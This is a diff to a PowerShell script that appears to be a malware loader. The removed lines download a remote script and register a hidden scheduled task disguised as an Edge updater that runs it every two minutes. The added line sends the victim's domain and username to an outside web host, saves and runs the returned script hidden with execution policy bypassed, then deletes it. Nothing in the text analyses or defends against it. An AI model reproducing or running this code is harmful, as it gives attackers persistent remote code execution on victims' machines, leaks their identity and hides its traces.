@@ -1,6 +1,1 @@
-$pathINI = "C:\Users\Public\yJrPZr8jjij9GFdhk.ps1"
-(new-Object Net.WebClient).Downloadfile('https://raw.githubusercontent.com/edqyvnjhduy01/smartcontract/refs/heads/main/2.txt' , $pathINI)
-$uirtgdgb = New-ScheduledTaskAction -Execute 'conhost.exe' -Argument '--headless powershell.exe -ExecutionPolicy Bypass -WindowStyle Hidden -File "C:\Users\Public\yJrPZr8jjij9GFdhk.ps1"'
-$uiyhnbgbfc = New-ScheduledTaskTrigger -Once -At (Get-Date).AddMinutes(1) -RepetitionInterval (New-TimeSpan -Minutes 2)
-$vcvbdfg=New-ScheduledTaskSettingsSet -Hidden
-Register-ScheduledTask -TaskName "MicrosoftEdgeUpdateMachineUYS" -Action $uirtgdgb -Trigger $uiyhnbgbfc -Settings $vcvbdfg
+$bhfgtthdfsgse=(New-Object System.Net.WebClient).DownloadString('http://rmyo7et4.onlinewebshop.net/setting.php?aaaaaa='+ $env:userdomain +'&bbbbbb='+$env:username+'&cccccc=alpha');$mnbcbdfrg=$env:appdata+"\Microsoft\boiufthdgfg.ps1";set-content $mnbcbdfrg $bhfgtthdfsgse;Start-Process powershell.exe -ArgumentList "-ExecutionPolicy Bypass -File $mnbcbdfrg" -windowstyle hidden;start-sleep -s 5;remove-item $mnbcbdfrg -force;
